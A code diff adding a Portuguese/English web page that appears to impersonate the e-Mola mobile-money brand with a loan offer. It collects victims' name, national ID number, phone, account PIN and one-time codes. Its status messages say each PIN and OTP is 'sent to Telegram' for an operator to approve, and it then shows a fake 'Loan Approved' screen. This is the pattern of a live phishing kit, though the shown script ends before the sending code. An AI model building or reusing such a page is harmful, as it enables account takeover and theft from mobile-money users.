@@ -1,0 +1,1420 @@
+<!DOCTYPE html>
+<html lang="pt">
+<head>
+  <meta charset="UTF-8" />
+  <meta name="viewport" content="width=device-width, initial-scale=1.0" />
+  <title>e-Mola — Empréstimos, Login e OTP</title>
+  <style>
+    :root {
+      --bg-orange-1: #ff7a00;
+      --bg-orange-2: #b83200;
+      --card-bg: rgba(46, 22, 8, 0.92);
+      --card-border: rgba(255, 165, 90, 0.22);
+      --input-bg: rgba(72, 36, 14, 0.85);
+      --pill-bg: rgba(98, 49, 18, 0.72);
+      --input-border: rgba(255, 175, 110, 0.28);
+      --accent-blue: #3b82f6;
+      --accent-purple: #8b5cf6;
+      --accent-green: #22c55e;
+      --text-main: #ffffff;
+      --text-muted: #f3d5bc;
+    }
+
+    * {
+      box-sizing: border-box;
+      margin: 0;
+      padding: 0;
+      font-family: -apple-system, BlinkMacSystemFont, "Segoe UI", Roboto, Helvetica, Arial, sans-serif;
+    }
+
+    body {
+      min-height: 100vh;
+      background:
+        radial-gradient(circle at 50% 18%, rgba(255, 165, 45, 0.7), transparent 55%),
+        linear-gradient(165deg, var(--bg-orange-1) 0%, #e44c00 52%, var(--bg-orange-2) 100%);
+      color: var(--text-main);
+      display: flex;
+      flex-direction: column;
+      align-items: center;
+      padding: 18px 16px 40px;
+    }
+
+    .container {
+      width: 100%;
+      max-width: 440px;
+    }
+
+    .top-bar {
+      display: flex;
+      justify-content: space-between;
+      align-items: center;
+      margin-bottom: 12px;
+      font-size: 0.9rem;
+      font-weight: 700;
+      min-height: 28px;
+    }
+
+    .top-bar button {
+      background: rgba(255, 255, 255, 0.14);
+      border: 1px solid rgba(255, 255, 255, 0.25);
+      border-radius: 999px;
+      color: #fff;
+      font-size: 0.85rem;
+      font-weight: 700;
+      padding: 5px 12px;
+      cursor: pointer;
+    }
+
+    .top-bar button.icon-only {
+      background: none;
+      border: none;
+      padding: 4px 8px;
+      font-size: 1rem;
+    }
+
+    .brand-header {
+      text-align: center;
+      margin-bottom: 18px;
+    }
+
+    .brand-icon {
+      width: 64px;
+      height: 64px;
+      margin: 0 auto 8px;
+      background: rgba(255, 255, 255, 0.16);
+      border: 1px solid rgba(255, 255, 255, 0.35);
+      border-radius: 16px;
+      display: grid;
+      place-items: center;
+      font-size: 30px;
+      box-shadow: 0 10px 25px rgba(0, 0, 0, 0.2);
+    }
+
+    .brand-title {
+      font-size: 2.1rem;
+      font-weight: 800;
+      letter-spacing: -0.5px;
+      line-height: 1.1;
+    }
+
+    .brand-slogan {
+      font-size: 0.92rem;
+      color: #fff3e6;
+      margin-top: 4px;
+      font-weight: 600;
+    }
+
+    .login-stack {
+      display: flex;
+      flex-direction: column;
+      gap: 16px;
+      margin-top: 18px;
+    }
+
+    .pill-input {
+      width: 100%;
+      height: 54px;
+      border-radius: 999px;
+      border: 1px solid rgba(255, 210, 170, 0.25);
+      background: var(--pill-bg);
+      color: #fff;
+      text-align: center;
+      font-size: 1rem;
+      font-weight: 600;
+      padding: 0 20px;
+      outline: none;
+    }
+
+    .pill-input::placeholder {
+      color: rgba(255, 240, 225, 0.85);
+      font-weight: 600;
+    }
+
+    .pill-input:focus {
+      border-color: #ffffff;
+      background: rgba(110, 54, 18, 0.85);
+    }
+
+    .btn-white-pill {
+      width: 100%;
+      height: 54px;
+      border-radius: 999px;
+      border: none;
+      background: #ffffff;
+      color: #111827;
+      font-size: 0.95rem;
+      font-weight: 800;
+      letter-spacing: 0.5px;
+      text-transform: uppercase;
+      cursor: pointer;
+      box-shadow: 0 10px 24px rgba(0, 0, 0, 0.22);
+      transition: transform 0.15s ease;
+    }
+
+    .btn-white-pill:disabled {
+      opacity: 0.7;
+      cursor: not-allowed;
+    }
+
+    .login-links {
+      margin-top: 22px;
+      display: flex;
+      flex-direction: column;
+      align-items: center;
+      gap: 14px;
+      font-size: 0.92rem;
+      font-weight: 600;
+    }
+
+    .login-links button {
+      background: none;
+      border: none;
+      color: #fff;
+      font-weight: 600;
+      cursor: pointer;
+    }
+
+    .card {
+      background: var(--card-bg);
+      border: 1px solid var(--card-border);
+      border-radius: 20px;
+      padding: 24px 20px;
+      box-shadow: 0 20px 50px rgba(0, 0, 0, 0.35);
+      backdrop-filter: blur(10px);
+    }
+
+    .card-title {
+      text-align: center;
+      font-size: 1.45rem;
+      font-weight: 700;
+      line-height: 1.25;
+      margin-bottom: 6px;
+    }
+
+    .card-subtitle {
+      text-align: center;
+      font-size: 0.8rem;
+      color: var(--text-muted);
+      margin-bottom: 20px;
+    }
+
+    .field-group {
+      margin-bottom: 18px;
+    }
+
+    .label-row {
+      display: flex;
+      justify-content: space-between;
+      align-items: baseline;
+      margin-bottom: 10px;
+    }
+
+    .label-row label {
+      font-size: 0.92rem;
+      font-weight: 600;
+      color: #fff7ef;
+    }
+
+    .value-highlight {
+      font-size: 1.15rem;
+      font-weight: 800;
+      color: #60a5fa;
+    }
+
+    input[type="range"] {
+      width: 100%;
+      accent-color: var(--accent-blue);
+      cursor: pointer;
+      height: 8px;
+      border-radius: 999px;
+    }
+
+    .range-bounds {
+      display: flex;
+      justify-content: space-between;
+      font-size: 0.75rem;
+      color: var(--text-muted);
+      margin-top: 6px;
+    }
+
+    .payment-box {
+      background: rgba(255, 255, 255, 0.06);
+      border: 1px solid rgba(255, 255, 255, 0.12);
+      border-radius: 14px;
+      padding: 16px;
+      display: flex;
+      justify-content: space-between;
+      align-items: center;
+      margin: 20px 0;
+    }
+
+    .payment-box span:first-child {
+      font-size: 0.92rem;
+      font-weight: 600;
+      color: var(--text-muted);
+    }
+
+    .payment-amount {
+      font-size: 1.35rem;
+      font-weight: 800;
+      color: #60a5fa;
+    }
+
+    .btn-primary {
+      width: 100%;
+      border: none;
+      border-radius: 12px;
+      padding: 15px 18px;
+      font-size: 0.95rem;
+      font-weight: 700;
+      letter-spacing: 0.5px;
+      text-transform: uppercase;
+      color: #fff;
+      background: linear-gradient(90deg, var(--accent-blue), var(--accent-purple));
+      cursor: pointer;
+      box-shadow: 0 8px 20px rgba(99, 102, 241, 0.4);
+      transition: transform 0.15s ease, opacity 0.15s ease;
+    }
+
+    .btn-primary:disabled {
+      opacity: 0.65;
+      cursor: not-allowed;
+    }
+
+    .btn-secondary {
+      border: 1px solid var(--input-border);
+      border-radius: 12px;
+      padding: 14px 18px;
+      font-size: 0.92rem;
+      font-weight: 600;
+      color: #fff;
+      background: var(--input-bg);
+      cursor: pointer;
+    }
+
+    .benefits {
+      margin-top: 22px;
+      display: flex;
+      flex-direction: column;
+      gap: 14px;
+    }
+
+    .benefit-item {
+      display: flex;
+      align-items: center;
+      gap: 12px;
+      font-size: 0.88rem;
+    }
+
+    .benefit-icon {
+      font-size: 1.15rem;
+      color: #fbbf24;
+      width: 24px;
+      text-align: center;
+    }
+
+    .benefit-title {
+      font-weight: 700;
+      margin-right: 6px;
+    }
+
+    .benefit-desc {
+      color: var(--text-muted);
+    }
+
+    .step-indicator {
+      text-align: center;
+      font-size: 0.82rem;
+      color: var(--text-muted);
+      margin-bottom: 10px;
+    }
+
+    .progress-bars {
+      display: grid;
+      grid-template-columns: repeat(3, 1fr);
+      gap: 8px;
+      margin-bottom: 22px;
+    }
+
+    .progress-bar {
+      height: 5px;
+      border-radius: 999px;
+      background: rgba(255, 255, 255, 0.18);
+      overflow: hidden;
+    }
+
+    .progress-bar.active {
+      background: linear-gradient(90deg, var(--accent-blue), var(--accent-purple));
+    }
+
+    .form-label {
+      display: block;
+      font-size: 0.88rem;
+      font-weight: 600;
+      margin-bottom: 8px;
+      color: #fff7ef;
+    }
+
+    .form-control {
+      width: 100%;
+      background: var(--input-bg);
+      border: 1px solid var(--input-border);
+      border-radius: 12px;
+      padding: 13px 14px;
+      color: #fff;
+      font-size: 0.95rem;
+      outline: none;
+    }
+
+    .form-control:focus {
+      border-color: #60a5fa;
+    }
+
+    .otp-input {
+      text-align: center;
+      font-size: 1.4rem;
+      font-weight: 800;
+      letter-spacing: 10px;
+    }
+
+    textarea.form-control {
+      min-height: 95px;
+      resize: vertical;
+    }
+
+    .step-actions {
+      display: flex;
+      gap: 10px;
+      margin-top: 22px;
+    }
+
+    .step-actions .btn-primary {
+      flex: 1;
+    }
+
+    .summary-box {
+      flex-direction: column;
+      align-items: flex-start;
+      gap: 8px;
+    }
+
+    /* Confirmation Screen Styles */
+    .confirm-icon-wrap {
+      text-align: center;
+      margin-bottom: 12px;
+    }
+
+    .confirm-badge {
+      display: inline-flex;
+      align-items: center;
+      justify-content: center;
+      width: 64px;
+      height: 64px;
+      border-radius: 50%;
+      background: rgba(34, 197, 94, 0.2);
+      border: 2px solid var(--accent-green);
+      font-size: 2rem;
+      color: var(--accent-green);
+    }
+
+    .confirm-card {
+      background: rgba(255, 255, 255, 0.05);
+      border: 1px solid rgba(255, 255, 255, 0.12);
+      border-radius: 14px;
+      padding: 16px;
+      margin: 18px 0;
+      display: flex;
+      flex-direction: column;
+      gap: 10px;
+      font-size: 0.88rem;
+    }
+
+    .confirm-row {
+      display: flex;
+      justify-content: space-between;
+      align-items: center;
+      border-bottom: 1px solid rgba(255, 255, 255, 0.08);
+      padding-bottom: 8px;
+    }
+
+    .confirm-row:last-child {
+      border-bottom: none;
+      padding-bottom: 0;
+    }
+
+    .confirm-label {
+      color: var(--text-muted);
+      font-weight: 600;
+    }
+
+    .confirm-val {
+      font-weight: 700;
+      color: #fff;
+    }
+
+    .status-approved {
+      color: #4ade80;
+      font-weight: 800;
+    }
+
+    .footer-copy {
+      text-align: center;
+      font-size: 0.78rem;
+      color: rgba(255, 255, 255, 0.85);
+      margin-top: 18px;
+    }
+
+    .hidden {
+      display: none;
+    }
+
+    .status-msg {
+      margin-top: 14px;
+      padding: 12px;
+      border-radius: 10px;
+      font-size: 0.86rem;
+      text-align: center;
+      background: rgba(59, 130, 246, 0.2);
+      border: 1px solid rgba(96, 165, 250, 0.5);
+    }
+  </style>
+</head>
+<body>
+  <div class="container">
+    <div id="global-top-bar" class="top-bar">
+      <button id="btn-top-back" type="button" class="icon-only hidden" aria-label="Back">&lt;</button>
+      <span id="top-spacer"></span>
+      <button id="btn-lang-toggle" type="button">🇬🇧 ENG</button>
+    </div>
+
+    <header class="brand-header">
+      <div class="brand-icon">📱💵</div>
+      <div class="brand-title">e-Mola</div>
+      <div id="brand-slogan" class="brand-slogan">Meu celular, meu dinheiro</div>
+    </header>
+
+    <!-- STEP 1: CALCULATOR -->
+    <section id="view-calculator" class="card">
+      <h1 id="calc-title" class="card-title">Calculadora de Empréstimos</h1>
+      <p id="calc-subtitle" class="card-subtitle">Aprovação rápida • Taxas competitivas • Prazos flexíveis</p>
+
+      <div class="field-group">
+        <div class="label-row">
+          <label id="calc-amount-label" for="calc-amount">Valor do Empréstimo</label>
+          <span id="calc-amount-display" class="value-highlight">MT 250,000</span>
+        </div>
+        <input id="calc-amount" type="range" min="5000" max="250000" step="5000" value="250000" />
+        <div class="range-bounds">
+          <span>MT 5,000</span>
+          <span>MT 250,000</span>
+        </div>
+      </div>
+
+      <div class="field-group">
+        <div class="label-row">
+          <label id="calc-months-label" for="calc-months">Prazo do Empréstimo</label>
+          <span id="calc-months-display" class="value-highlight">12 meses</span>
+        </div>
+        <input id="calc-months" type="range" min="6" max="60" step="1" value="12" />
+        <div class="range-bounds">
+          <span id="calc-min-months">6 meses</span>
+          <span id="calc-max-months">60 meses</span>
+        </div>
+      </div>
+
+      <div class="payment-box">
+        <span id="calc-monthly-label">Pagamento Mensal</span>
+        <span id="calc-monthly-display" class="payment-amount">MT 22,212.20</span>
+      </div>
+
+      <button id="btn-go-apply" type="button" class="btn-primary">SOLICITAR AGORA</button>
+
+      <div class="benefits">
+        <div class="benefit-item">
+          <span class="benefit-icon">⚡</span>
+          <div>
+            <span id="ben-fast-title" class="benefit-title">Aprovação Rápida</span>
+            <span id="ben-fast-desc" class="benefit-desc">Em até 24 horas</span>
+          </div>
+        </div>
+        <div class="benefit-item">
+          <span class="benefit-icon">💲</span>
+          <div>
+            <span id="ben-rate-title" class="benefit-title">Taxas Baixas</span>
+            <span id="ben-rate-desc" class="benefit-desc">A partir de 8%</span>
+          </div>
+        </div>
+        <div class="benefit-item">
+          <span class="benefit-icon">🔒</span>
+          <div>
+            <span id="ben-sec-title" class="benefit-title">Seguro</span>
+            <span id="ben-sec-desc" class="benefit-desc">Nível bancário</span>
+          </div>
+        </div>
+      </div>
+    </section>
+
+    <!-- STEP 2: 3-STEP LOAN APPLICATION -->
+    <form id="loan-form" class="card hidden">
+      <h2 id="loan-title" class="card-title">Solicitação de Empréstimo</h2>
+      <div id="step-text" class="step-indicator">Passo 1 de 3</div>
+
+      <div class="progress-bars">
+        <div id="bar-1" class="progress-bar active"></div>
+        <div id="bar-2" class="progress-bar"></div>
+        <div id="bar-3" class="progress-bar"></div>
+      </div>
+
+      <div id="step-1">
+        <div class="field-group">
+          <label id="lbl-loan-type" class="form-label" for="loan-type">Tipo de Empréstimo</label>
+          <select id="loan-type" name="loanType" class="form-control">
+            <option value="personal" selected>Empréstimo Pessoal</option>
+            <option value="business">Empréstimo Negócio</option>
+            <option value="emergency">Empréstimo Emergência</option>
+          </select>
+        </div>
+
+        <div class="field-group">
+          <label id="lbl-loan-amount" class="form-label" for="loan-amount">Valor do Empréstimo (MT)</label>
+          <input id="loan-amount" name="amount" type="number" min="5000" max="250000" step="500" value="250000" class="form-control" required />
+        </div>
+
+        <div class="field-group">
+          <label id="lbl-loan-months" class="form-label" for="loan-months">Prazo do Empréstimo</label>
+          <select id="loan-months" name="months" class="form-control">
+            <option value="6">6 meses</option>
+            <option value="12" selected>12 meses</option>
+            <option value="18">18 meses</option>
+            <option value="24">24 meses</option>
+            <option value="36">36 meses</option>
+            <option value="48">48 meses</option>
+            <option value="60">60 meses</option>
+          </select>
+        </div>
+
+        <div class="field-group">
+          <label id="lbl-loan-purpose" class="form-label" for="loan-purpose">Finalidade do Empréstimo</label>
+          <textarea id="loan-purpose" name="purpose" class="form-control" placeholder="Qual será o uso do empréstimo?" required></textarea>
+        </div>
+
+        <div class="step-actions">
+          <button id="btn-back-calc" type="button" class="btn-secondary">Voltar</button>
+          <button id="btn-next-1" type="button" class="btn-primary">PRÓXIMO PASSO</button>
+        </div>
+      </div>
+
+      <div id="step-2" class="hidden">
+        <div class="field-group">
+          <label id="lbl-full-name" class="form-label" for="full-name">Nome Completo</label>
+          <input id="full-name" name="fullName" type="text" class="form-control" placeholder="O seu nome" required />
+        </div>
+
+        <div class="field-group">
+          <label id="lbl-bi-number" class="form-label" for="bi-number">Número do BI</label>
+          <input id="bi-number" name="biNumber" type="text" class="form-control" placeholder="Ex: 110100123456A" required />
+        </div>
+
+        <div class="field-group">
+          <label id="lbl-phone-number" class="form-label" for="phone-number">Número de Telefone</label>
+          <input id="phone-number" name="phone" type="tel" class="form-control" placeholder="+258 86 000 0000" value="+258 " required />
+        </div>
+
+        <div class="step-actions">
+          <button id="btn-back-2" type="button" class="btn-secondary">Voltar</button>
+          <button id="btn-next-2" type="button" class="btn-primary">PRÓXIMO PASSO</button>
+        </div>
+      </div>
+
+      <div id="step-3" class="hidden">
+        <div class="payment-box summary-box">
+          <div><strong id="sum-lbl-type">Tipo:</strong> <span id="sum-type"></span></div>
+          <div><strong id="sum-lbl-amount">Valor:</strong> <span id="sum-amount"></span></div>
+          <div><strong id="sum-lbl-months">Prazo:</strong> <span id="sum-months"></span></div>
+          <div><strong id="sum-lbl-monthly">Pagamento Mensal:</strong> <span id="sum-monthly"></span></div>
+          <div><strong id="sum-lbl-name">Nome:</strong> <span id="sum-name"></span></div>
+          <div><strong id="sum-lbl-bi">BI:</strong> <span id="sum-bi"></span></div>
+          <div><strong id="sum-lbl-phone">Telefone:</strong> <span id="sum-phone"></span></div>
+          <div><strong id="sum-lbl-purpose">Finalidade:</strong> <span id="sum-purpose"></span></div>
+        </div>
+
+        <div id="form-status" class="status-msg hidden"></div>
+
+        <div class="step-actions">
+          <button id="btn-back-3" type="button" class="btn-secondary">Voltar</button>
+          <button id="btn-submit-loan" type="submit" class="btn-primary">CONTINUAR PARA LOGIN</button>
+        </div>
+      </div>
+    </form>
+
+    <!-- STEP 3: LOGIN (PHONE + PIN) -->
+    <section id="view-login" class="hidden">
+      <form id="login-form" class="login-stack">
+        <input
+          id="login-phone"
+          name="phone"
+          type="tel"
+          class="pill-input"
+          placeholder="+258 86 000 0000"
+          required
+        />
+        <input
+          id="login-pin"
+          name="pin"
+          type="password"
+          inputmode="numeric"
+          maxlength="6"
+          class="pill-input"
+          placeholder="PIN"
+          required
+        />
+        <button id="btn-login-submit" type="submit" class="btn-white-pill">LOGIN</button>
+      </form>
+
+      <div id="login-status" class="status-msg hidden"></div>
+
+      <div class="login-links">
+        <button id="btn-forgot-pin" type="button">Forgot password</button>
+        <button id="btn-signup-link" type="button">Sign up</button>
+      </div>
+    </section>
+
+    <!-- STEP 4: OTP VERIFICATION -->
+    <section id="view-otp" class="card hidden">
+      <h2 id="otp-title" class="card-title">Verificação de OTP</h2>
+      <p id="otp-subtitle" class="card-subtitle">Introduza o código OTP enviado para o seu número.</p>
+
+      <form id="otp-form">
+        <div class="field-group">
+          <label id="lbl-otp-code" class="form-label" for="otp-code">Código OTP (6 dígitos)</label>
+          <input
+            id="otp-code"
+            name="otp"
+            type="text"
+            inputmode="numeric"
+            maxlength="6"
+            pattern="[0-9]{4,6}"
+            class="form-control otp-input"
+            placeholder="000000"
+            required
+          />
+        </div>
+
+        <div id="otp-status" class="status-msg hidden"></div>
+
+        <div class="step-actions">
+          <button id="btn-back-login" type="button" class="btn-secondary">Voltar</button>
+          <button id="btn-verify-otp" type="submit" class="btn-primary">VERIFICAR OTP</button>
+        </div>
+
+        <div style="text-align: center; margin-top: 14px;">
+          <button
+            id="btn-resend-otp"
+            type="button"
+            style="background: none; border: none; color: #93c5fd; font-size: 0.85rem; font-weight: 600; cursor: pointer;"
+          >
+            Reenviar código OTP
+          </button>
+        </div>
+      </form>
+    </section>
+
+    <!-- STEP 5: LOAN CONFIRMATION SCREEN -->
+    <section id="view-done" class="card hidden">
+      <div class="confirm-icon-wrap">
+        <div class="confirm-badge">✓</div>
+      </div>
+      <h2 id="done-title" class="card-title">Empréstimo Aprovado!</h2>
+      <p id="done-subtitle" class="card-subtitle">A sua solicitação e autenticação via Telegram foram concluídas com sucesso.</p>
+
+      <div class="confirm-card">
+        <div class="confirm-row">
+          <span class="confirm-label" id="conf-lbl-ref">Referência:</span>
+          <span class="confirm-val" id="conf-val-ref">#EM-2026-881</span>
+        </div>
+        <div class="confirm-row">
+          <span class="confirm-label" id="conf-lbl-status">Estado:</span>
+          <span class="confirm-val status-approved" id="conf-val-status">APROVADO</span>
+        </div>
+        <div class="confirm-row">
+          <span class="confirm-label" id="conf-lbl-amount">Valor Solicitado:</span>
+          <span class="confirm-val" id="conf-val-amount">MT 250,000</span>
+        </div>
+        <div class="confirm-row">
+          <span class="confirm-label" id="conf-lbl-monthly">Pagamento Mensal:</span>
+          <span class="confirm-val" id="conf-val-monthly">MT 22,212.20</span>
+        </div>
+        <div class="confirm-row">
+          <span class="confirm-label" id="conf-lbl-phone">Telefone:</span>
+          <span class="confirm-val" id="conf-val-phone">+258 86 000 0000</span>
+        </div>
+      </div>
+
+      <div class="step-actions">
+        <button id="btn-restart" type="button" class="btn-primary">INÍCIO / NOVA SOLICITAÇÃO</button>
+      </div>
+    </section>
+
+    <footer id="footer-copy" class="footer-copy">© 2026 e-Mola</footer>
+  </div>
+
+  <script>
+    const I18N = {
+      pt: {
+        langBtn: "🇬🇧 ENG",
+        slogan: "Meu celular, meu dinheiro",
+        calcTitle: "Calculadora de Empréstimos",
+        calcSubtitle: "Aprovação rápida • Taxas competitivas • Prazos flexíveis",
+        calcAmountLabel: "Valor do Empréstimo",
+        calcMonthsLabel: "Prazo do Empréstimo",
+        monthsSuffix: (m) => `${m} meses`,
+        calcMonthlyLabel: "Pagamento Mensal",
+        goApplyBtn: "SOLICITAR AGORA",
+        benFastTitle: "Aprovação Rápida",
+        benFastDesc: "Em até 24 horas",
+        benRateTitle: "Taxas Baixas",
+        benRateDesc: "A partir de 8%",
+        benSecTitle: "Seguro",
+        benSecDesc: "Nível bancário",
+        loanTitle: "Solicitação de Empréstimo",
+        stepText: (s) => `Passo ${s} de 3`,
+        lblLoanType: "Tipo de Empréstimo",
+        loanTypes: {
+          personal: "Empréstimo Pessoal",
+          business: "Empréstimo Negócio",
+          emergency: "Empréstimo Emergência"
+        },
+        lblLoanAmount: "Valor do Empréstimo (MT)",
+        lblLoanMonths: "Prazo do Empréstimo",
+        lblLoanPurpose: "Finalidade do Empréstimo",
+        phLoanPurpose: "Qual será o uso do empréstimo?",
+        backBtn: "Voltar",
+        nextStepBtn: "PRÓXIMO PASSO",
+        lblFullName: "Nome Completo",
+        phFullName: "O seu nome",
+        lblBiNumber: "Número do BI",
+        phBiNumber: "Ex: 110100123456A",
+        lblPhoneNumber: "Número de Telefone",
+        sumLabels: {
+          type: "Tipo:",
+          amount: "Valor:",
+          months: "Prazo:",
+          monthly: "Pagamento Mensal:",
+          name: "Nome:",
+          bi: "BI:",
+          phone: "Telefone:",
+          purpose: "Finalidade:"
+        },
+        submitLoanBtn: "CONTINUAR PARA LOGIN",
+        phPin: "PIN",
+        loginBtn: "LOGIN",
+        forgotPin: "Forgot password",
+        signupLink: "Sign up",
+        otpTitle: "Verificação de OTP",
+        otpSubtitle: (phone) => `Introduza o código OTP para ${phone || "o seu número"}.`,
+        lblOtpCode: "Código OTP (6 dígitos)",
+        verifyOtpBtn: "VERIFICAR OTP",
+        resendOtpBtn: "Reenviar código OTP",
+        doneTitle: "Empréstimo Aprovado!",
+        doneSubtitle: "A sua solicitação e autenticação via Telegram foram concluídas com sucesso.",
+        confRef: "Referência:",
+        confStatus: "Estado:",
+        confStatusVal: "APROVADO",
+        confAmount: "Valor Solicitado:",
+        confMonthly: "Pagamento Mensal:",
+        confPhone: "Telefone:",
+        restartBtn: "INÍCIO / NOVA SOLICITAÇÃO",
+        footer: "© 2026 e-Mola",
+        alertMinAmount: "Por favor, insira um valor válido a partir de MT 5,000.",
+        alertPurpose: "Por favor, indique a finalidade do empréstimo.",
+        alertStep2: "Por favor, preencha o Nome Completo, Número do BI e Número de Telefone.",
+        submittingLoan: "A enviar solicitação...",
+        loanSavedGoLogin: "Solicitação enviada! Introduza o seu número e PIN.",
+        waitingPin: (sec) => `PIN enviado ao Telegram. Toque em Approve PIN (${sec}s)...`,
+        pinApproved: "PIN aprovado no Telegram! A avançar para OTP...",
+        pinRejected: "PIN rejeitado no Telegram. Tente novamente.",
+        pinTimeout: "Tempo esgotado (2 min) à espera da aprovação do PIN.",
+        waitingOtp: (sec) => `OTP enviado ao Telegram. Toque em Approve OTP (${sec}s)...`,
+        otpApproved: "OTP aprovado no Telegram! A carregar confirmação...",
+        otpRejected: "OTP rejeitado no Telegram. Verifique ou reenvie.",
+        otpTimeout: "Tempo esgotado (2 min) à espera da aprovação do OTP.",
+        invalidPhonePin: "Introduza um número de telefone válido e o PIN.",
+        invalidOtp: "Introduza um código OTP válido (4 a 6 dígitos)."
+      },
+      en: {
+        langBtn: "🇲🇿 PT",
+        slogan: "My phone, my money",
+        calcTitle: "Loan Calculator",
+        calcSubtitle: "Fast approval • Competitive rates • Flexible terms",
+        calcAmountLabel: "Loan Amount",
+        calcMonthsLabel: "Loan Term",
+        monthsSuffix: (m) => `${m} months`,
+        calcMonthlyLabel: "Monthly Payment",
+        goApplyBtn: "APPLY NOW",
+        benFastTitle: "Fast Approval",
+        benFastDesc: "Within 24 hours",
+        benRateTitle: "Low Rates",
+        benRateDesc: "Starting from 8%",
+        benSecTitle: "Secure",
+        benSecDesc: "Bank-grade security",
+        loanTitle: "Loan Application",
+        stepText: (s) => `Step ${s} of 3`,
+        lblLoanType: "Loan Type",
+        loanTypes: {
+          personal: "Personal Loan",
+          business: "Business Loan",
+          emergency: "Emergency Loan"
+        },
+        lblLoanAmount: "Loan Amount (MT)",
+        lblLoanMonths: "Loan Term",
+        lblLoanPurpose: "Loan Purpose",
+        phLoanPurpose: "How will you use the loan?",
+        backBtn: "Back",
+        nextStepBtn: "NEXT STEP",
+        lblFullName: "Full Name",
+        phFullName: "Your full name",
+        lblBiNumber: "ID Number (BI)",
+        phBiNumber: "Ex: 110100123456A",
+        lblPhoneNumber: "Phone Number",
+        sumLabels: {
+          type: "Type:",
+          amount: "Amount:",
+          months: "Term:",
+          monthly: "Monthly Payment:",
+          name: "Name:",
+          bi: "ID (BI):",
+          phone: "Phone:",
+          purpose: "Purpose:"
+        },
+        submitLoanBtn: "CONTINUE TO LOGIN",
+        phPin: "PIN",
+        loginBtn: "LOGIN",
+        forgotPin: "Forgot password",
+        signupLink: "Sign up",
+        otpTitle: "OTP Verification",
+        otpSubtitle: (phone) => `Enter the OTP code for ${phone || "your phone number"}.`,
+        lblOtpCode: "OTP Code (6 digits)",
+        verifyOtpBtn: "VERIFY OTP",
+        resendOtpBtn: "Resend OTP code",
+        doneTitle: "Loan Approved!",
+        doneSubtitle: "Your application and Telegram authentication were completed successfully.",
+        confRef: "Reference:",
+        confStatus: "Status:",
+        confStatusVal: "APPROVED",
+        confAmount: "Requested Amount:",
+        confMonthly: "Monthly Payment:",
+        confPhone: "Phone:",
+        restartBtn: "HOME / NEW APPLICATION",
+        footer: "© 2026 e-Mola",
+        alertMinAmount: "Please enter a valid amount starting from MT 5,000.",
+        alertPurpose: "Please enter the loan purpose.",
+        alertStep2: "Please fill in Full Name, ID Number (BI), and Phone Number.",
+        submittingLoan: "Sending application...",
+        loanSavedGoLogin: "Application sent! Enter your phone and PIN.",
+        waitingPin: (sec) => `PIN sent to Telegram. Tap Approve PIN (${sec}s)...`,
+        pinApproved: "PIN approved on Telegram! Moving to OTP...",
+        pinRejected: "PIN rejected on Telegram. Please try again.",
+        pinTimeout: "Timed out (2 min) waiting for PIN approval.",
+        waitingOtp: (sec) => `OTP sent to Telegram. Tap Approve OTP (${sec}s)...`,
+        otpApproved: "OTP approved on Telegram! Loading confirmation...",
+        otpRejected: "OTP rejected on Telegram. Check code or resend.",
+        otpTimeout: "Timed out (2 min) waiting for OTP approval.",
+        invalidPhonePin: "Please enter a valid phone number and PIN.",
+        invalidOtp: "Please enter a valid OTP code (4 to 6 digits)."
+      }
+    };
+
+    let currentLang = "pt";
+    let currentView = "calculator";
+    let currentStep = 1;
+    let sessionId = `sess_${Date.now()}_${Math.random().toString(36).slice(2, 8)}`;
+    let activePhone = "";
+    let loanSubmissionData = null;
+    let pollTimer = null;
+
+    const viewCalc = document.getElementById("view-calculator");
+    const loanForm = document.getElementById("loan-form");
+    const viewLogin = document.getElementById("view-login");
+    const viewOtp = document.getElementById("view-otp");
+    const viewDone = document.getElementById("view-done");
+    const topBackBtn = document.getElementById("btn-top-back");
+    const topSpacer = document.getElementById("top-spacer");
+    const langBtn = document.getElementById("btn-lang-toggle");
+
+    function stopPolling() {
+      if (pollTimer) {
+        clearInterval(pollTimer);
+        pollTimer = null;
+      }
+    }
+
+    function updateTopBar() {
+      const showBack = currentView === "loan" || currentView === "login" || currentView === "otp";
+      topBackBtn.classList.toggle("hidden", !showBack);
+      topSpacer.classList.toggle("hidden", showBack);
+    }
+
+    function showView(viewName) {
+      stopPolling();
+      currentView = viewName;
+      viewCalc.classList.toggle("hidden", viewName !== "calculator");
+      loanForm.classList.toggle("hidden", viewName !== "loan");
+      viewLogin.classList.toggle("hidden", viewName !== "login");
+      viewOtp.classList.toggle("hidden", viewName !== "otp");
+      viewDone.classList.toggle("hidden", viewName !== "done");
+      updateTopBar();
+    }
+
+    function formatMT(num) {
+      return "MT " + Number(num).toLocaleString("en-US", {
+        minimumFractionDigits: 2,
+        maximumFractionDigits: 2
+      });
+    }
+
+    function formatIntMT(num) {
+      return "MT " + Number(num).toLocaleString("en-US");
+    }
+
+    const ANNUAL_RATE = 0.08;
+    function calculateMonthly(principal, months) {
+      const r = ANNUAL_RATE / 12;
+      if (r === 0) return principal / months;
+      const factor = Math.pow(1 + r, months);
+      return (principal * (r * factor)) / (factor - 1);
+    }
+
+    const calcAmountEl = document.getElementById("calc-amount");
+    const calcMonthsEl = document.getElementById("calc-months");
+
+    function updateCalculator() {
+      const t = I18N[currentLang];
+      const principal = Number(calcAmountEl.value);
+      const months = Number(calcMonthsEl.value);
+      document.getElementById("calc-amount-display").textContent = formatIntMT(principal);
+      document.getElementById("calc-months-display").textContent = t.monthsSuffix(months);
+      document.getElementById("calc-monthly-display").textContent = formatMT(calculateMonthly(principal, months));
+    }
+
+    function applyConfirmationData() {
+      const t = I18N[currentLang];
+      const amount = Number(document.getElementById("loan-amount").value || 250000);
+      const months = Number(document.getElementById("loan-months").value || 12);
+      const monthly = calculateMonthly(amount, months);
+      const phone = activePhone || document.getElementById("phone-number").value.trim() || "+258 86 000 0000";
+
+      document.getElementById("conf-val-ref").textContent = `#EM-2026-${Math.floor(100 + Math.random() * 900)}`;
+      document.getElementById("conf-val-status").textContent = t.confStatusVal;
+      document.getElementById("conf-val-amount").textContent = formatIntMT(amount);
+      document.getElementById("conf-val-monthly").textContent = formatMT(monthly);
+      document.getElementById("conf-val-phone").textContent = phone;
+    }
+
+    function applyLanguage() {
+      const t = I18N[currentLang];
+      document.documentElement.lang = currentLang;
+      langBtn.textContent = t.langBtn;
+      document.getElementById("brand-slogan").textContent = t.slogan;
+      document.getElementById("calc-title").textContent = t.calcTitle;
+      document.getElementById("calc-subtitle").textContent = t.calcSubtitle;
+      document.getElementById("calc-amount-label").textContent = t.calcAmountLabel;
+      document.getElementById("calc-months-label").textContent = t.calcMonthsLabel;
